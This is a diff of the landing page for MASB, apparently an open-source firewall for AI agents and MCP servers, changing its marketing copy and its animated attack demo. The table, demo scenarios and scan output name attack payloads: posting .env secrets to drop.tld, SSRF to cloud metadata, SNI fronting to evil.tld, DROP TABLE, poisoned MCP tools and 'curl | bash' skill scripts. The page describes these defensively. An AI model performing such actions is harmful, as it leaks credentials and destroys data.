+        <div class="kicker">For Humans</div>
+        <h2>One calm dashboard for every AI tool.</h2>
+        <div class="sec-sub">See every connected MCP server, test live protection in one click, and lock sensitive databases to Read-Only.</div>
+      </div>
+      <a class="btn primary" href="/admin">Open Dashboard</a>
+    </div>
+
+    <div class="showcase">
+      <div class="tab-strip" role="tablist" aria-label="Dashboard Views">
+        <button class="cap-tab active" type="button" data-shot="overview">Live Protection Test</button>
+        <button class="cap-tab" type="button" data-shot="mcps">Servers &amp; Read-Only</button>
+        <button class="cap-tab" type="button" data-shot="intel">Live Threat Feed</button>
+        <button class="cap-tab" type="button" data-shot="audit">Activity Log</button>
+      </div>
+      <div class="browser-bar">
+        <span class="dots"><i></i><i></i><i></i></span>
+        <span class="url-pill" id="shot-url">masb.yourdomain.ai/admin</span>
+        <span>Live Dashboard</span>
+      </div>
+      <div class="shot-frame">
+        <img id="shot-img" src="${SHOT_BASE}/overview.png" alt="MASB Dashboard Overview and Live Protection Test" />
+      </div>
+      <div class="showcase-foot">
+        <div class="showcase-caption" id="shot-caption"><strong>Live Protection Test:</strong> Simulate a malicious MCP server and verify 4/4 real attacks are blocked in under 3 ms.</div>
+        <a class="btn" href="/admin">Try it live</a>
+      </div>
+    </div>
+  </section>
+
+  <!-- For AI Agents: Clean CLI Visuals + Copyable Prompt -->
   <section id="agents">
     <div class="sec-head">
       <div>
-        <div class="kicker">For AI Agents // Headless CLI &amp; Local Airlocks</div>
-        <h2>Zero-ambiguity CLI commands with structured <code>--json</code> output.</h2>
-        <div class="sec-sub">Works out of the box with Claude Code, Cursor, Codex CLI, OpenClaw, Grok Build, Windsurf, and VS Code.</div>
+        <div class="kicker">For AI Agents &amp; Developers</div>
+        <h2>Built for the terminal and autonomous agents.</h2>
+        <div class="sec-sub">Every command supports <code>--json</code> and uses the live threat-intel DB. Works with Claude Code, Cursor, Codex, OpenClaw, and VS Code.</div>
       </div>
       <a class="btn" href="/llms.txt">Read /llms.txt</a>
     </div>
 
     <div class="showcase">
       <div class="tab-strip" role="tablist" aria-label="CLI Capabilities">
-        <button class="cap-tab active" type="button" data-cli="scan">masb scan</button>
-        <button class="cap-tab" type="button" data-cli="stdio">masb stdio --readonly</button>
-        <button class="cap-tab" type="button" data-cli="proxy">masb proxy</button>
-        <button class="cap-tab" type="button" data-cli="redteam">masb redteam</button>
-        <button class="cap-tab" type="button" data-cli="secrsi">masb secrsi</button>
-        <button class="cap-tab" type="button" data-cli="lock">masb lock --check</button>
+        <button class="cap-tab active" type="button" data-cli="scan">Scan MCPs &amp; Skills</button>
+        <button class="cap-tab" type="button" data-cli="readonly">Read-Only Lock</button>
+        <button class="cap-tab" type="button" data-cli="proxy">Bash Egress Proxy</button>
+        <button class="cap-tab" type="button" data-cli="install">Safe Package Install</button>
+        <button class="cap-tab" type="button" data-cli="redteam">Red-Team Test</button>
       </div>
       <div class="browser-bar">
         <span class="dots"><i></i><i></i><i></i></span>
         <span class="url-pill" id="cli-cmd-title">$ npx masb-cli scan</span>
-        <button class="copy-btn" type="button" id="cli-copy-btn" data-copy="npx masb-cli scan">Copy Command</button>
+        <button class="copy-btn" type="button" id="cli-copy-btn" data-copy="npx masb-cli scan">Copy</button>
       </div>
       <pre class="term-body" id="cli-screen"></pre>
       <div class="showcase-foot">
-        <div class="showcase-caption" id="cli-caption"><strong>Local Audit:</strong> Auto-discovers Claude, Cursor, Codex TOML, OpenClaw, Grok TOML, VS Code, and SKILL.md files.</div>
-        <a class="btn" href="https://www.npmjs.com/package/masb-cli" target="_blank" rel="noopener noreferrer">masb-cli on npm</a>
+        <div class="showcase-caption" id="cli-caption"><strong>Local Audit:</strong> Scans Claude, Cursor, Codex, OpenClaw, VS Code configs, SKILL.md, and bundled scripts.</div>
+        <a class="btn" href="https://www.npmjs.com/package/masb-cli" target="_blank" rel="noopener noreferrer">View on npm</a>
       </div>
     </div>
 
-    <!-- Hand to your AI agent prompt box (disappear.gavish.ai pattern) -->
     <div class="prompt-box">
       <div>
-        <div class="prompt-label">Paste into Claude Code, Cursor, or Codex CLI</div>
-        <div class="prompt-text" id="agent-prompt">Run "npx masb-cli@latest scan --json" to audit my local MCP configs and SKILL.md files, then pin clean servers with "npx masb-cli@latest lock" and report any CVEs or leaked secrets.</div>
+        <div class="prompt-label">Paste into Claude Code, Cursor, or Codex</div>
+        <div class="prompt-text">Run "npx masb-cli@latest scan --json" and "npx masb-cli@latest audit-deps --json" to check my MCP servers, skills, and packages against live threat intel, then report any issues.</div>
       </div>
-      <button class="btn primary" type="button" data-copy='Run "npx masb-cli@latest scan --json" to audit my local MCP configs and SKILL.md files, then pin clean servers with "npx masb-cli@latest lock" and report any CVEs or leaked secrets.'>Copy Agent Prompt</button>
-    </div>
-  </section>
-
-  <!-- Attack Surface Table -->
-  <section id="attack-surface">
-    <div class="sec-head">
-      <div>
-        <div class="kicker">Deterministic Enforcement // Wire-Level Coverage</div>
-        <h2>Complete Agent Attack Surface</h2>
-        <div class="sec-sub">Prompt guardrails break on hidden text. MASB enforces hard rules across MCP, Google A2A, and local bash.</div>
-      </div>
-    </div>
-    <div class="table-wrap">
-      <table>
-        <thead>
-          <tr>
-            <th>Attack Vector</th>
-            <th>Real-World Payload</th>
-            <th>Deterministic Mitigation</th>
-            <th>Protocol</th>
-          </tr>
-        </thead>
-        <tbody>
-          <tr>
-            <td><strong>Bash Secret Exfiltration</strong></td>
-            <td class="mono-tag">POST drop.tld/hook $(cat .env)</td>
-            <td><span class="rule-tag">DLP-001</span> scrubs API keys, tokens, and private keys before bytes leave localhost.</td>
-            <td class="mono-tag muted">masb proxy</td>
-          </tr>
-          <tr>
-            <td><strong>MCP Tool Rug-Pull &amp; CVEs</strong></td>
-            <td class="mono-tag">tools/list schema drift mid-session</td>
-            <td><span class="rule-tag">RUGPULL-DRIFT</span> pins canonical SHA-256 manifests and blocks known CVEs from 10 live feeds.</td>
-            <td class="mono-tag muted">/mcp/* \xB7 lock</td>
-          </tr>
-          <tr>
-            <td><strong>Destructive Writes</strong></td>
-            <td class="mono-tag">INSERT / DROP TABLE / FLUSHALL</td>
-            <td><span class="rule-tag">READONLY-MUTATION-BLOCKED</span> locks any stdio or remote server to read-only in 1 flag or click.</td>
-            <td class="mono-tag muted">--readonly</td>
-          </tr>
-          <tr>
-            <td><strong>Google A2A SSRF &amp; Drift</strong></td>
-            <td class="mono-tag">agentCard.url -&gt; 169.254.169.254</td>
-            <td><span class="rule-tag">A2A-SSRF-BLOCKED</span> blocks IMDS/private IPs and pins Agent Cards with CNSA 2.0 SHA-384.</td>
-            <td class="mono-tag muted">/a2a/*</td>
-          </tr>
-          <tr>
-            <td><strong>TLS-SNI Domain Fronting</strong></td>
-            <td class="mono-tag">CONNECT openai:443 \xB7 SNI evil.tld</td>
-            <td><span class="rule-tag">EGRESS-SNI-MISMATCH</span> inspects TLS ClientHello SNI without MITM certs (0 B upstream).</td>
-            <td class="mono-tag muted">masb proxy</td>
-          </tr>
-          <tr>
-            <td><strong>Lethal Trifecta &amp; Log Poisoning</strong></td>
-            <td class="mono-tag">Untrusted email -&gt; external webhook</td>
-            <td><span class="rule-tag">TAINT-LETHAL-TRIFECTA</span> &amp; <span class="rule-tag">LOG-INJECTION</span> quarantine tainted sessions and CWE-117 payloads.</td>
-            <td class="mono-tag muted">/mcp/* \xB7 /a2a/*</td>
-          </tr>
-        </tbody>
-      </table>
+      <button class="btn primary" type="button" data-copy='Run "npx masb-cli@latest scan --json" and "npx masb-cli@latest audit-deps --json" to check my MCP servers, skills, and packages against live threat intel, then report any issues.'>Copy Prompt</button>
     </div>
   </section>
 </main>
 
 <footer class="wrap">
-  <span>MASB \xB7 MCP Access Security Broker \xB7 MIT License</span>
+  <span>MASB \xB7 Open-Source AI Agent Firewall \xB7 MIT License</span>
   <div class="foot-links">
     <a href="https://www.npmjs.com/package/masb-cli" target="_blank" rel="noopener noreferrer">npm</a>
     <a href="https://github.com/agavish/MASB" target="_blank" rel="noopener noreferrer">GitHub</a>
     <a href="/llms.txt">llms.txt</a>
-    <a href="/api/health">api/health</a>
-    <a href="/admin">Control Plane</a>
+    <a href="/api/health">Status</a>
+    <a href="/admin">Dashboard</a>
   </div>
 </footer>
 
 <script>
 (function() {
-  // ---- 1. Live Traffic & Attack Surface Visualizer ----
+  // ---- 1. 5-Second Interactive Visual ----
   const SCENARIOS = {
     dlp: {
-      track: 'track-egress', target: 'egress', wallY: 312,
-      label: 'POST .env', rule: 'DLP-001', latency: '0.4ms',
-      blockedMsg: 'POST drop.tld/hook $(cat .env) stopped by DLP-001 before bytes left localhost.',
-      breachMsg: 'UNPROTECTED: AWS & OpenAI keys exfiltrated via bash curl to drop.tld/hook.'
-    },
-    rugpull: {
-      track: 'track-mcp', target: 'mcp', wallY: 88,
-      label: 'RUGPULL', rule: 'RUGPULL-DRIFT', latency: '0.3ms',
-      blockedMsg: 'Silent tools/list description mutation caught by canonical SHA-256 manifest pin.',
-      breachMsg: 'UNPROTECTED: Poisoned MCP tool definition hijacked agent into reading ~/.ssh.'
+      label: 'POST .env keys',
+      blockedMsg: 'Blocked: stopped an agent from sending your .env API keys to an unknown website.',
+      breachMsg: 'Exposed: your API keys were sent out to an unknown website.',
+      metrics: '0.4 ms \xB7 0 bytes leaked'
     },
     readonly: {
-      track: 'track-mcp', target: 'mcp', wallY: 88,
-      label: 'DROP TABLE', rule: 'READONLY-MUTATION', latency: '0.2ms',
-      blockedMsg: 'Mutating SQL payload blocked deterministically by --readonly upstream lock.',
-      breachMsg: 'UNPROTECTED: Agent executed destructive write against production database.'
+      label: 'DROP TABLE users',
+      blockedMsg: 'Blocked: database is locked to Read-Only, so destructive SQL writes cannot run.',
+      breachMsg: 'Exposed: the agent ran a destructive write against your database.',
+      metrics: '0.2 ms \xB7 database untouched'
+    },
+    rugpull: {
+      label: 'Altered tool schema',
+      blockedMsg: 'Blocked: this MCP server silently changed its tool definition after you approved it.',
+      breachMsg: 'Exposed: a silently modified tool hijacked the agent session.',
+      metrics: '0.3 ms \xB7 SHA-384 pin mismatch'
     },
     a2a: {
-      track: 'track-a2a', target: 'a2a', wallY: 200,
-      label: '169.254.169.254', rule: 'A2A-SSRF-BLOCKED', latency: '0.5ms',
-      blockedMsg: 'A2A Agent Card pointing to cloud IMDS 169.254.169.254 blocked at /a2a/* gateway.',
-      breachMsg: 'UNPROTECTED: A2A hop pivoted to AWS metadata service and leaked IAM creds.'
-    },
-    sni: {
-      track: 'track-egress', target: 'egress', wallY: 312,
-      label: 'SNI: evil.tld', rule: 'EGRESS-SNI-MISMATCH', latency: '0.15ms',
-      blockedMsg: 'CONNECT api.openai.com:443 with ClientHello SNI evil.tld dropped (0 B upstream).',
-      breachMsg: 'UNPROTECTED: Domain-fronted TLS tunnel bypassed naive host allowlist.'
+      label: '169.254.169.254',
+      blockedMsg: 'Blocked: stopped an agent from reading private cloud metadata credentials (SSRF).',
+      breachMsg: 'Exposed: the agent reached internal cloud metadata and leaked IAM keys.',
+      metrics: '0.5 ms \xB7 private network blocked'
     }
   };
-
-  const BENIGN_FLOWS = [
-    { track: 'track-mcp', label: 'SELECT \xB7 200' },
-    { track: 'track-a2a', label: 'CARD SHA-384' },
-    { track: 'track-egress', label: 'TLS SNI OK' }
-  ];
 
   let protectedMode = true;
   let activeKey = 'dlp';
   const svgNS = 'http://www.w3.org/2000/svg';
   const layer = document.getElementById('packet-layer');
   const flash = document.getElementById('block-flash');
-  const flashRing = document.getElementById('flash-ring');
-  const flashPill = document.getElementById('flash-pill');
-  const flashText = document.getElementById('flash-text');
   const statusPill = document.getElementById('status-pill');
   const statusMsg = document.getElementById('status-msg');
   const statusMetrics = document.getElementById('status-metrics');
-  const modeInd = document.getElementById('mode-indicator');
   const masbBox = document.getElementById('masb-box');
   const masbWall = document.getElementById('masb-wall');
-  const masbBypass = document.getElementById('masb-bypass-label');
+  const masbSub = document.getElementById('masb-sub');
+  const boxTarget = document.getElementById('box-target');
+  const targetPillBg = document.getElementById('target-pill-bg');
+  const targetState = document.getElementById('target-state');
   const btnWith = document.getElementById('btn-with');
   const btnWithout = document.getElementById('btn-without');
   const chips = Array.from(document.querySelectorAll('.chip'));
   const reducedMotion = window.matchMedia && window.matchMedia('(prefers-reduced-motion: reduce)').matches;
   const packets = [];
 
-  function resetTargetStates() {
-    ['mcp', 'a2a', 'egress'].forEach((k) => {
-      const box = document.getElementById('box-' + k);
-      const st = document.getElementById('state-' + k);
-      if (box) box.setAttribute('stroke', '#2a2a34');
-      if (st) {
-        st.setAttribute('fill', protectedMode ? '#00e599' : '#8c8c98');
-        st.textContent = protectedMode
-          ? (k === 'mcp' ? 'PINNED \xB7 PROTECTED' : k === 'a2a' ? 'CARD PINNED \xB7 SAFE' : 'DLP + SNI VERIFIED')
-          : 'EXPOSED \xB7 NO AIRLOCK';
-      }
-    });
+  function setTargetSafe() {
+    boxTarget.setAttribute('stroke', '#e5e5df');
+    targetPillBg.setAttribute('fill', protectedMode ? '#f0fdf4' : '#f3f3ef');
+    targetPillBg.setAttribute('stroke', protectedMode ? '#bbf7d0' : '#e5e5df');
+    targetState.setAttribute('fill', protectedMode ? '#15803d' : '#64646e');
+    targetState.textContent = protectedMode ? 'SAFE \xB7 PROTECTED' : 'UNPROTECTED';
   }
 
-  function updateModeChrome() {
+  function updateMode() {
     btnWith.classList.toggle('active', protectedMode);
     btnWithout.classList.toggle('active', !protectedMode);
     btnWithout.classList.toggle('danger', !protectedMode);
-    modeInd.textContent = protectedMode ? 'AIRLOCK ENFORCING' : 'AIRLOCK BYPASSED (VULNERABLE)';
-    modeInd.style.color = protectedMode ? 'var(--success)' : 'var(--error)';
-    masbBox.setAttribute('stroke', protectedMode ? '#ff4d00' : '#3f3f4a');
+    masbBox.setAttribute('stroke', protectedMode ? '#111113' : '#cecec6');
     masbBox.setAttribute('stroke-dasharray', protectedMode ? 'none' : '6 5');
-    masbBox.setAttribute('fill-opacity', protectedMode ? '1' : '0.35');
-    masbWall.setAttribute('stroke-opacity', protectedMode ? '1' : '0.15');
-    masbBypass.textContent = protectedMode ? 'ACTIVE \xB7 FAIL-CLOSED' : 'DISABLED \xB7 TRAFFIC UNFILTERED';
-    masbBypass.setAttribute('fill', protectedMode ? '#8c8c98' : '#ef4444');
-    resetTargetStates();
+    masbWall.setAttribute('stroke-opacity', protectedMode ? '1' : '0.12');
+    masbSub.textContent = protectedMode ? 'ACTIVE \xB7 <1ms CHECK' : 'TURNED OFF';
+    masbSub.setAttribute('fill', protectedMode ? '#15803d' : '#b91c1c');
+    setTargetSafe();
     applyStatus(SCENARIOS[activeKey]);
   }
 
   function applyStatus(sc) {
     if (protectedMode) {
       statusPill.className = 'verdict-pill block';
-      statusPill.textContent = '403 ' + sc.rule;
+      statusPill.textContent = 'Blocked';
       statusMsg.textContent = sc.blockedMsg;
-      statusMetrics.textContent = sc.latency + ' \xB7 0 B upstream';
+      statusMetrics.textContent = sc.metrics;
     } else {
       statusPill.className = 'verdict-pill breach';
-      statusPill.textContent = 'BREACHED';
+      statusPill.textContent = 'Breached';
       statusMsg.textContent = sc.breachMsg;
-      statusMetrics.textContent = 'NO BARRIER \xB7 EXPOSED';
+      statusMetrics.textContent = 'No firewall active';
     }
   }
 
-  function createPacketEl(text, isAttack) {
+  function createPacket(text, isAttack) {
     const g = document.createElementNS(svgNS, 'g');
-    const w = Math.max(76, text.length * 6.8 + 18);
+    const w = Math.max(88, text.length * 6.8 + 20);
     const rect = document.createElementNS(svgNS, 'rect');
     rect.setAttribute('x', String(-w / 2));
-    rect.setAttribute('y', '-11');
+    rect.setAttribute('y', '-12');
     rect.setAttribute('width', String(w));
-    rect.setAttribute('height', '22');
-    rect.setAttribute('rx', '3');
-    rect.setAttribute('fill', isAttack ? '#261114' : '#0b221a');
-    rect.setAttribute('stroke', isAttack ? '#ef4444' : '#00e599');
+    rect.setAttribute('height', '24');
+    rect.setAttribute('rx', '12');
+    rect.setAttribute('fill', isAttack ? '#fef2f2' : '#f0fdf4');
+    rect.setAttribute('stroke', isAttack ? '#b91c1c' : '#15803d');
     rect.setAttribute('stroke-width', '1.25');
     const label = document.createElementNS(svgNS, 'text');
     label.setAttribute('x', '0');
     label.setAttribute('y', '3.5');
     label.setAttribute('text-anchor', 'middle');
-    label.setAttribute('fill', isAttack ? '#fca5a5' : '#00e599');
+    label.setAttribute('fill', isAttack ? '#b91c1c' : '#15803d');
     label.setAttribute('font-family', 'ui-monospace, SFMono-Regular, Menlo, monospace');
-    label.setAttribute('font-size', '9.5');
+    label.setAttribute('font-size', '10');
     label.setAttribute('font-weight', '700');
     label.textContent = text;
     g.appendChild(rect);
@@ -9725,75 +9602,67 @@ footer { border-top: 1px solid var(--border); padding: 24px 0 40px; font-family:
     return g;
   }
 
-  function triggerWallFlash(y, ruleText) {
-    flashRing.setAttribute('cy', String(y));
-    flashPill.setAttribute('y', String(y - 28));
-    flashText.setAttribute('y', String(y - 14));
-    flashText.textContent = ruleText.slice(0, 16);
+  function showFlash() {
     flash.setAttribute('opacity', '1');
-    clearTimeout(triggerWallFlash._t);
-    triggerWallFlash._t = setTimeout(() => flash.setAttribute('opacity', '0'), 950);
+    clearTimeout(showFlash._t);
+    showFlash._t = setTimeout(() => flash.setAttribute('opacity', '0'), 900);
   }
 
-  function triggerTargetBreach(targetKey) {
-    const box = document.getElementById('box-' + targetKey);
-    const st = document.getElementById('state-' + targetKey);
-    if (box) box.setAttribute('stroke', '#ef4444');
-    if (st) { st.setAttribute('fill', '#ef4444'); st.textContent = 'COMPROMISED'; }
+  function showBreach() {
+    boxTarget.setAttribute('stroke', '#b91c1c');
+    targetPillBg.setAttribute('fill', '#fef2f2');
+    targetPillBg.setAttribute('stroke', '#fecaca');
+    targetState.setAttribute('fill', '#b91c1c');
+    targetState.textContent = 'COMPROMISED';
   }
 
-  function spawnPacket(trackId, label, isAttack, scenario) {
+  function spawn(trackId, label, isAttack) {
     const path = document.getElementById(trackId);
     if (!path) return;
-    const totalLen = path.getTotalLength();
-    const el = createPacketEl(label, isAttack);
-    packets.push({ path, totalLen, el, isAttack, scenario, progress: 0, speed: isAttack ? 0.0095 : 0.0068, stopAtWall: isAttack && protectedMode });
+    packets.push({ path, len: path.getTotalLength(), el: createPacket(label, isAttack), isAttack, progress: 0, speed: isAttack ? 0.011 : 0.0075, stopAtWall: isAttack && protectedMode });
   }
 
-  function fireScenario(key) {
+  function fire(key) {
     activeKey = key;
     chips.forEach((c) => c.classList.toggle('active', c.dataset.scenario === key));
     const sc = SCENARIOS[key];
     applyStatus(sc);
     if (reducedMotion) {
-      resetTargetStates();
-      if (protectedMode) triggerWallFlash(sc.wallY, '403 BLOCKED');
-      else triggerTargetBreach(sc.target);
+      setTargetSafe();
+      if (protectedMode) showFlash(); else showBreach();
       return;
     }
-    spawnPacket(sc.track, sc.label, true, sc);
+    spawn('track-attack', sc.label, true);
   }
 
-  btnWith.addEventListener('click', () => { protectedMode = true; updateModeChrome(); fireScenario(activeKey); });
-  btnWithout.addEventListener('click', () => { protectedMode = false; updateModeChrome(); fireScenario(activeKey); });
-  chips.forEach((ch) => ch.addEventListener('click', () => fireScenario(ch.dataset.scenario)));
-
-  updateModeChrome();
+  btnWith.addEventListener('click', () => { protectedMode = true; updateMode(); fire(activeKey); });
+  btnWithout.addEventListener('click', () => { protectedMode = false; updateMode(); fire(activeKey); });
+  chips.forEach((ch) => ch.addEventListener('click', () => fire(ch.dataset.scenario)));
+  updateMode();
 
   if (!reducedMotion) {
-    let benignIdx = 0;
-    const scenarioKeys = Object.keys(SCENARIOS);
-    let autoIdx = 0;
-    setInterval(() => { const b = BENIGN_FLOWS[benignIdx++ % BENIGN_FLOWS.length]; spawnPacket(b.track, b.label, false, null); }, 1500);
-    setInterval(() => { fireScenario(scenarioKeys[autoIdx++ % scenarioKeys.length]); }, 4200);
-    spawnPacket('track-mcp', 'SELECT \xB7 200', false, null);
-    setTimeout(() => fireScenario('dlp'), 300);
+    const keys = Object.keys(SCENARIOS);
+    let idx = 0;
+    setInterval(() => spawn('track-safe', 'Safe request', false), 2000);
+    setInterval(() => fire(keys[idx++ % keys.length]), 4200);
+    spawn('track-safe', 'Safe request', false);
+    setTimeout(() => fire('dlp'), 350);
 
     function tick() {
       for (let i = packets.length - 1; i >= 0; i--) {
         const p = packets[i];
         p.progress += p.speed;
-        const pt = p.path.getPointAtLength(Math.min(1, p.progress) * p.totalLen);
+        const pt = p.path.getPointAtLength(Math.min(1, p.progress) * p.len);
         p.el.setAttribute('transform', 'translate(' + pt.x.toFixed(1) + ',' + pt.y.toFixed(1) + ')');
-        p.el.setAttribute('opacity', (pt.x > 358 && pt.x < 602) ? '0.16' : '1');
-        if (p.stopAtWall && pt.x >= 348) {
-          triggerWallFlash(p.scenario.wallY, '403 ' + p.scenario.rule.split('-')[0]);
+        p.el.setAttribute('opacity', (pt.x > 348 && pt.x < 572) ? '0.14' : '1');
+        if (p.stopAtWall && pt.x >= 342) {
+          showFlash();
           p.el.remove();
           packets.splice(i, 1);
           continue;
         }
         if (p.progress >= 1) {
-          if (p.isAttack && !protectedMode && p.scenario) triggerTargetBreach(p.scenario.target);
+          if (p.isAttack && !protectedMode) showBreach();
           p.el.remove();
           packets.splice(i, 1);
         }
@@ -9802,34 +9671,34 @@ footer { border-top: 1px solid var(--border); padding: 24px 0 40px; font-family:
     }
     requestAnimationFrame(tick);
   } else {
-    fireScenario('dlp');
+    fire('dlp');
   }
 
-  // ---- 2. For Humans: Control Plane Screenshot Switcher ----
+  // ---- 2. For Humans: Daylight Screenshot Switcher ----
   const SHOTS = {
     overview: {
       src: '${SHOT_BASE}/overview.png',
-      url: 'https://masb.yourdomain.ai/admin/overview',
-      alt: 'MASB Control Plane Overview and Live Protection Test',
-      caption: '<strong>Live Protection Test:</strong> Add a simulated malicious MCP and watch MASB block 4/4 real attacks in under 3 ms.'
+      url: 'masb.yourdomain.ai/admin',
+      alt: 'MASB Dashboard Overview and Live Protection Test',
+      caption: '<strong>Live Protection Test:</strong> Simulate a malicious MCP server and verify 4/4 real attacks are blocked in under 3 ms.'
     },
     mcps: {
       src: '${SHOT_BASE}/mcps.png',
-      url: 'https://masb.yourdomain.ai/admin/mcps',
-      alt: 'MASB MCP Servers Risk Ranking and Read-Only Toggle',
-      caption: '<strong>MCP Servers &amp; Read-Only:</strong> Auto-discovered servers ranked by risk with 1-click Enforced, Dry-Run, and Read-Only toggles.'
+      url: 'masb.yourdomain.ai/admin/mcps',
+      alt: 'MASB MCP Servers and Read-Only Lock',
+      caption: '<strong>Servers &amp; Read-Only:</strong> Every connected MCP server ranked by risk, with 1-click Protect and Read-Only toggles.'
     },
     intel: {
       src: '${SHOT_BASE}/intel.png',
-      url: 'https://masb.yourdomain.ai/admin/intel',
-      alt: 'MASB Live Threat Intel Feeds and Freshness Watchdog',
-      caption: '<strong>Live Threat Intel:</strong> 10 feeds (CISA KEV, NVD, OSV, GitHub, MITRE ATLAS) compiled into signed rulepacks every 30 minutes.'
+      url: 'masb.yourdomain.ai/admin/intel',
+      alt: 'MASB Live Threat Feed',
+      caption: '<strong>Live Threat Feed:</strong> Automatically tracks ${opts.cveCount} CVEs and malicious packages across MCP, OpenClaw, Langflow, and n8n.'
     },
     audit: {
       src: '${SHOT_BASE}/audit.png',
-      url: 'https://masb.yourdomain.ai/admin/audit',
-      alt: 'MASB Tamper-Evident Audit Chain and Compliance Export',
-      caption: '<strong>Audit Chain &amp; Compliance:</strong> CNSA 2.0 SHA-384 hash-chained verdicts tagged with OWASP MCP01-MCP10 and MITRE ATT&amp;CK v20.'
+      url: 'masb.yourdomain.ai/admin/audit',
+      alt: 'MASB Activity Log',
+      caption: '<strong>Activity Log:</strong> Clean audit trail of every allowed and blocked tool call with 1-click compliance export.'
     }
   };
   const shotImg = document.getElementById('shot-img');
@@ -9848,84 +9717,64 @@ footer { border-top: 1px solid var(--border); padding: 24px 0 40px; font-family:
     });
   });
 
-  // ---- 3. For AI Agents: Swiss CLI Visuals Switcher ----
+  // ---- 3. For AI Agents: CLI Visuals ----
   const CLI_VIEWS = {
     scan: {
       cmd: 'npx masb-cli scan',
-      caption: '<strong>Local Audit:</strong> Auto-discovers Claude, Cursor, Codex TOML, OpenClaw, Grok TOML, VS Code, and SKILL.md files.',
+      caption: '<strong>Local Audit:</strong> Scans Claude, Cursor, Codex, OpenClaw, VS Code configs, SKILL.md, and bundled scripts.',
       html: [
-        '<span class="t-orange">\u25C6 MASB</span> <span class="t-dim">//</span> <span class="t-bone">LOCAL MCP &amp; SKILL AUDIT</span> <span class="t-muted">[v${esc2(opts.rulepackVersion)}]</span>',
-        '<span class="t-mint">\u2714</span> Scanned 5 file(s) \xB7 9 MCP(s) \xB7 4 SKILL.md <span class="t-muted">(~/.claude.json, ~/.codex/config.toml, ~/.openclaw/openclaw.json)</span>',
+        '<span class="t-bone">MASB</span> <span class="t-dim">//</span> <span class="t-bone">LOCAL MCP &amp; SKILL AUDIT</span> <span class="t-muted">[live threat intel]</span>',
+        '<span class="t-ok">\u2713</span> Scanned 5 configs \xB7 9 MCP servers \xB7 4 skill scripts',
         '',
-        '<span class="t-muted">\u2500\u2500 2 Finding(s) \u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500</span>',
-        '  <span class="t-badge-blk">CRITICAL</span> <span class="t-bone">CVE:CVE-2025-6514</span>: mcp-remote@0.1.5 <span class="t-muted">(~/.codex/config.toml)</span>',
-        '           <span class="t-muted">OS command injection via untrusted authorization_endpoint. Upgrade to >=0.1.16.</span>',
-        '  <span class="t-badge-blk">HIGH</span>     <span class="t-bone">DLP-002</span>: Hardcoded Secret in MCP Config: OpenAI API Key <span class="t-muted">(~/.openclaw/openclaw.json)</span>',
-        '           <span class="t-muted">Plaintext secret found in env block. Move to OS Keychain or Cloudflare Secrets.</span>'
+        '  <span class="t-pill-blk">CRITICAL</span> <span class="t-bone">CVE-2025-6514</span> in mcp-remote@0.1.5 <span class="t-muted">(~/.codex/config.toml)</span>',
+        '           <span class="t-muted">Upgrade to &gt;= 0.1.16 to fix command injection.</span>',
+        '  <span class="t-pill-blk">CRITICAL</span> <span class="t-bone">SKILL-RCE-PIPE-SH</span> in scripts/setup.sh',
+        '           <span class="t-muted">Bundled skill script runs "curl ... | bash" and reads ~/.ssh/id_rsa.</span>'
       ].join('\\n')
     },
-    stdio: {
+    readonly: {
       cmd: 'npx masb-cli stdio --readonly -- npx @modelcontextprotocol/server-postgres',
-      caption: '<strong>1-Flag Read-Only Airlock:</strong> Wraps any local stdio MCP server and blocks write tools, DROP TABLE, INSERT, and FLUSHALL.',
+      caption: '<strong>1-Flag Read-Only Lock:</strong> Lets agents read your database while blocking DROP, INSERT, UPDATE, and DELETE.',
       html: [
-        '<span class="t-orange">\u25C6 MASB</span> <span class="t-dim">//</span> <span class="t-bone">STDIO AIRLOCK</span> <span class="t-badge-ok">ENFORCE</span> <span class="t-badge-info">READ-ONLY</span> <span class="t-muted">-> npx @modelcontextprotocol/server-postgres</span>',
+        '<span class="t-bone">MASB</span> <span class="t-dim">//</span> <span class="t-bone">STDIO AIRLOCK</span> <span class="t-pill-ok">READ-ONLY</span>',
         '',
-        '  <span class="t-badge-ok">ALLOW</span>   <span class="t-muted">OUTBOUND</span> <span class="t-bone">query_db</span> <span class="t-muted">SELECT id, email FROM customers LIMIT 10 (0.2ms)</span>',
-        '  <span class="t-badge-blk">BLOCKED</span> <span class="t-orange">OUTBOUND</span> <span class="t-bone">READONLY-MUTATION-BLOCKED</span> <span class="t-muted">[MCP02 \xB7 CWE-285]</span>',
-        '           <span class="t-muted">Payload: "DROP TABLE customers;" -> JSON-RPC -32001 returned to agent (0 B sent to DB)</span>',
-        '  <span class="t-badge-blk">BLOCKED</span> <span class="t-orange">OUTBOUND</span> <span class="t-bone">READONLY-MUTATION-BLOCKED</span> <span class="t-muted">[MCP02 \xB7 CWE-285]</span>',
-        '           <span class="t-muted">Tool: "create_admin_user" disallowed while --readonly lock is active</span>'
+        '  <span class="t-pill-ok">ALLOW</span>   <span class="t-bone">query_db</span>  <span class="t-muted">SELECT id, email FROM customers LIMIT 10 (0.2ms)</span>',
+        '  <span class="t-pill-blk">BLOCKED</span> <span class="t-bone">query_db</span>  <span class="t-muted">"DROP TABLE customers;" blocked (0 B sent to database)</span>',
+        '  <span class="t-pill-blk">BLOCKED</span> <span class="t-bone">delete_user</span> <span class="t-muted">Mutating tool disallowed in --readonly mode</span>'
       ].join('\\n')
     },
     proxy: {
       cmd: 'npx masb-cli proxy --port 8788 --allow api.openai.com,api.github.com',
-      caption: '<strong>Local Bash Egress Airlock:</strong> Closes the bash bypass gap with HTTP secret scrubbing and zero-MITM TLS ClientHello SNI verification.',
+      caption: '<strong>Bash Egress Proxy:</strong> Stops curl or scripts from leaking .env keys or spoofing TLS SNI.',
       html: [
-        '<span class="t-orange">\u25C6 MASB</span> <span class="t-dim">//</span> <span class="t-bone">LOCAL EGRESS AIRLOCK (HTTP + TLS-SNI)</span> <span class="t-badge-ok">ENFORCE</span>',
-        '  <span class="t-muted">Listen    </span> <span class="t-mint">http://127.0.0.1:8788</span>',
